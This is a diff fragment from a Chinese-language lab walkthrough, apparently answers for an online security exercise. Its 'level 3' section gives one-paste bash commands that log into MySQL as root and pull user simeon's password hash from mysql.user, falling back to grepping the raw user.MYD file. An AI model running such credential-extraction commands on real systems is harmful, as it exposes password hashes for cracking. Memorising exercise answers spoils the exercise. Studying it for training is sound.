@@ -608,7 +608,7 @@ done
 
 ### 第 3 关：提取用户 `simeon` 的 MySQL Hash（终端一键粘贴）
 ```bash
-bash /data/workspace/myshixun/env/init.sh
+GIT_TERMINAL_PROMPT=0 bash /data/workspace/myshixun/env/init.sh
 HASH=$(mysql -uroot -proot -Nse "SELECT UPPER(TRIM(LEADING '*' FROM Password)) FROM mysql.user WHERE User='simeon' LIMIT 1;" 2>/dev/null)
 [ -z "$HASH" ] && HASH=$(mysql -uroot -proot -Nse "SELECT UPPER(TRIM(LEADING '*' FROM authentication_string)) FROM mysql.user WHERE User='simeon' LIMIT 1;" 2>/dev/null)
 [ -z "$HASH" ] && HASH=$(grep -aoE 'simeon.{0,30}\*[0-9A-Fa-f]{40}' /usr/local/mysql/data/mysql/user.MYD 2>/dev/null | grep -oE '[0-9A-Fa-f]{40}' | tr 'a-f' 'A-F' | head -n 1)
